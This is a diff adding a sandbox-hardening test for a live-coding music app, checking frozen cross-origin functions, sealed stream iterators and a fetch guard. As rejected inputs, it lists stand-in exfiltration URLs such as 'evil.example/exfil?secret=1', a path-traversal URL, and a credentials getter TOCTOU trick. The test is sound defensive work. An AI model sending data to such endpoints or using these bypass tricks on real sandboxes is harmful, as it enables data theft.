@@ -7670,6 +7670,102 @@ test("Pass 91: AudioWorklet.prototype.port and AudioWorkletGlobalScope.port are 
   execFileSync(process.execPath, ["--input-type=module", "-e", script], { stdio: "pipe" });
 });
 
+test("lockSandboxBuiltins seals cross-origin parent/top/location functions, wrapStreamAsyncIteratorProto seals stopped-boot Hydra iterators, and desktop Strudel blocks XHR & arbitrary fetch", async () => {
+  const { execFileSync } = await import("node:child_process");
+  const script = `
+    import assert from "node:assert/strict";
+    import { readFileSync } from "node:fs";
+    import { installReusedFrameAsyncGuards } from "./shared/frame-sandbox.ts";
+    import { installStrudelFetchGuard, isAllowedStrudelFetchUrl, lockSandboxBuiltins } from "./shared/strudel-sandbox.ts";
+
+    // 1. Cross-origin parent/top & parent.location cached functions must be sealed by lockSandboxBuiltins().
+    const fakeParentLoc = {};
+    Object.defineProperty(fakeParentLoc, "replace", { value: function replace() {}, configurable: true, writable: false });
+    Object.defineProperty(fakeParentLoc, "href", { set: function setHref() {}, configurable: true });
+    const fakeParent = {
+      postMessage: function postMessage() {},
+      blur: function blur() {},
+      focus: function focus() {},
+      close: function close() {},
+    };
+    Object.defineProperty(fakeParent, "location", { get: () => fakeParentLoc, set: function setLoc() {}, configurable: true });
+    Object.defineProperty(fakeParent, "window", { get: () => fakeParent, configurable: true });
+    const fakeTarget = { parent: fakeParent, top: fakeParent, location: { href: "http://127.0.0.1:43210/strudel/" } };
+    lockSandboxBuiltins({ target: fakeTarget });
+    assert.equal(Object.isExtensible(fakeParent.postMessage), false);
+    assert.equal(Object.isExtensible(fakeParent.blur), false);
+    assert.equal(Object.isExtensible(Object.getOwnPropertyDescriptor(fakeParent, "window").get), false);
+    assert.equal(Object.isExtensible(Object.getOwnPropertyDescriptor(fakeParent, "location").set), false);
+    assert.equal(Object.isExtensible(fakeParentLoc.replace), false);
+    assert.equal(Object.isExtensible(Object.getOwnPropertyDescriptor(fakeParentLoc, "href").set), false);
+    assert.throws(() => Object.defineProperty(fakeParent.postMessage, "__leak", { value: 1, configurable: false }), TypeError);
+    assert.throws(() => Object.defineProperty(Object.getOwnPropertyDescriptor(fakeParentLoc, "href").set, "__leak", { value: 1, configurable: false }), TypeError);
+
+    // 2. installReusedFrameAsyncGuards with isActive: () => false (Hydra boot) must still seal %ReadableStreamAsyncIteratorPrototype%.
+    const rsProto = Object.getPrototypeOf(new ReadableStream().values());
+    let active = false;
+    installReusedFrameAsyncGuards({ label: "HydraTest", getEpoch: () => 1, isActive: () => active });
+    assert.equal(Object.isExtensible(rsProto), false, "%ReadableStreamAsyncIteratorPrototype% must be non-extensible even when isActive() is false at boot");
+    assert.equal(Object.isExtensible(rsProto.next), false, "wrapped .next must be non-extensible");
+    assert.equal(Object.isExtensible(rsProto.return), false, "wrapped .return must be non-extensible");
+    const tagDesc = Object.getOwnPropertyDescriptor(rsProto, Symbol.toStringTag);
+    if (tagDesc) assert.equal(tagDesc.configurable, false, "[Symbol.toStringTag] must be non-configurable");
+    assert.throws(() => Object.defineProperty(rsProto, "__smuggle", { value: 1, configurable: false }), TypeError);
+    assert.throws(() => Object.defineProperty(rsProto.next, "__smuggle", { value: 1, configurable: false }), TypeError);
+
+    // 3. isAllowedStrudelFetchUrl & installStrudelFetchGuard allow same-origin, built-in soundfonts, and soundMap sample URLs, while rejecting arbitrary HTTPS/POST/traversal.
+    const soundMap = {
+      get: () => ({
+        bd: { data: { samples: ["https://cdn.example.com/kit/bd#1.wav"] } },
+        wt_pad: { data: { tables: { c3: ["https://cdn.example.com/wt/c3.wav"] } } },
+      }),
+      set: () => {},
+    };
+    const baseHref = "http://127.0.0.1:43210/strudel/index.html";
+    assert.equal(isAllowedStrudelFetchUrl("/strudel/samples/kick.wav", soundMap, baseHref), true);
+    assert.equal(isAllowedStrudelFetchUrl("https://felixroos.github.io/webaudiofontdata/sound/0000_JCLive_sf2_file.js", soundMap, baseHref), true);
+    assert.equal(isAllowedStrudelFetchUrl("https://cdn.example.com/kit/bd%231.wav", soundMap, baseHref), true);
+    assert.equal(isAllowedStrudelFetchUrl("https://cdn.example.com/wt/c3.wav", soundMap, baseHref), true);
+    assert.equal(isAllowedStrudelFetchUrl("https://evil.example/exfil?secret=1", soundMap, baseHref), false);
+    assert.equal(isAllowedStrudelFetchUrl("https://felixroos.github.io/webaudiofontdata/sound/../../evil.js", soundMap, baseHref), false);
+    assert.equal(isAllowedStrudelFetchUrl("https://felixroos.github.io/webaudiofontdata/sound/piano.js?leak=1", soundMap, baseHref), false);
+
+    let fetchCalls = 0;
+    const seenInits = [];
+    const fetchTarget = {
+      fetch: async (url, init) => { fetchCalls++; seenInits.push(init); return { ok: true, url: String(url) }; },
+    };
+    installStrudelFetchGuard({ target: fetchTarget, getSoundMap: () => soundMap, baseHref });
+    await fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav");
+    assert.equal(fetchCalls, 1);
+    await assert.rejects(() => fetchTarget.fetch("https://evil.example/exfil?s=1"), /Direct fetch\\(\\) is disabled/);
+    await assert.rejects(() => fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav", { method: "POST" }), /Direct fetch\\(\\) is disabled/);
+    await assert.rejects(() => fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav", { body: "x" }), /Direct fetch\\(\\) is disabled/);
+    await assert.rejects(() => fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav", { credentials: "include" }), /Direct fetch\\(\\) is disabled/);
+    await assert.rejects(() => fetchTarget.fetch(new Request("https://cdn.example.com/kit/bd%231.wav", { credentials: "include" })), /Direct fetch\\(\\) is disabled/);
+    assert.equal(fetchCalls, 1);
+
+    // Getter-TOCTOU on init.credentials must not reach native fetch with "include".
+    let credReads = 0;
+    const toctouInit = { get credentials() { return credReads++ === 0 ? "omit" : "include"; } };
+    await fetchTarget.fetch("https://cdn.example.com/kit/bd%231.wav", toctouInit);
+    assert.equal(credReads, 1);
+    assert.equal(seenInits[1]?.credentials, "omit");
+
+    // installStrudelFetchGuard must throw fail-closed when fetch is missing or non-configurable.
+    const lockedTarget = {};
+    Object.defineProperty(lockedTarget, "fetch", { value: async () => ({ ok: true }), configurable: false, writable: false });
+    assert.throws(() => installStrudelFetchGuard({ target: lockedTarget, getSoundMap: () => soundMap, baseHref }), /non-configurable/);
+    assert.throws(() => installStrudelFetchGuard({ target: {}, getSoundMap: () => soundMap, baseHref }), /missing or non-configurable/);
+
+    // 4. Static check: strudel/main.ts unconditionally blocks XMLHttpRequest and installs fetch guard in desktop mode.
+    const strudelSrc = readFileSync("./strudel/main.ts", "utf8");
+    assert.match(strudelSrc, /:\\s*\\["initStrudel",\\s*"XMLHttpRequest",\\s*\\.\\.\\.REUSED_FRAME_BLOCKED_OBSERVERS\\]/);
+    assert.match(strudelSrc, /if \\(!IS_WEB_MODE\\) \\{\\s*installStrudelFetchGuard\\(/);
+  `;
+  execFileSync(process.execPath, ["--input-type=module", "-e", script], { stdio: "pipe" });
+});
+
 
 
 
